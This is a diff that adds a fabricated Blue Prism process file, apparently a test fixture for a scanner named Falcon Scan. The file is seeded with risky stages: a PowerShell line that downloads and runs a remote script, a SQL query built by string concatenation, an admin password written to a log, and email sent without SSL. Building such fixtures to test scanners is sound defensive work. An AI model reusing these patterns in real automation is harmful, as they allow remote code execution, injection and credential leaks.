@@ -1,0 +1,18 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!-- Panda Test Blue Prism process - RISKY example. Made up for testing Falcon Scan; every value is fake. -->
+<process name="Panda Test Vendor Process" version="1.0" bpversion="6.10.0" narrative="">
+  <stage stageid="s1" name="Start" type="Start"/>
+  <stage stageid="s2" name="Admin Password" type="Data"><datatype>password</datatype><exposure>Environment</exposure></stage>
+  <stage stageid="s3" name="Run As" type="Data"><datatype>text</datatype><initialvalue>PANDA\jsmith</initialvalue></stage>
+  <stage stageid="s4" name="Edit registry" type="Action"><resource object="Utility - Windows Registry" action="Write Key"/></stage>
+  <stage stageid="s5" name="Send report" type="Action"><resource object="Utility - Email" action="Send">
+    <inputs><input type="text" name="To" expr="&quot;panda.tester@gmail.com&quot;"/><input type="flag" name="Use SSL" expr="False"/></inputs></resource></stage>
+  <stage stageid="s6" name="Query orders" type="Calculation"><expression>"SELECT * FROM orders WHERE customer = '" &amp; [Customer] &amp; "'"</expression></stage>
+  <stage stageid="s7" name="Fetch tool" type="Code"><code>iex (New-Object Net.WebClient).DownloadString('https://dev.panda-test.example.invalid/x.ps1')</code></stage>
+  <stage stageid="s8" name="Log it" type="Action"><resource object="Utility - Logger" action="Write Log">
+    <inputs><input type="text" name="Text" expr="&quot;pw: &quot; &amp; [Admin Password]"/></inputs></resource></stage>
+  <stage stageid="s9" name="Quiet step" type="Action"><loginhibit onsuccess="true"/></stage>
+  <stage stageid="s10" name="Handle" type="Recover"/>
+  <stage stageid="s11" name="Carry on" type="Resume"/>
+  <stage stageid="s12" name="End" type="End"/>
+</process>
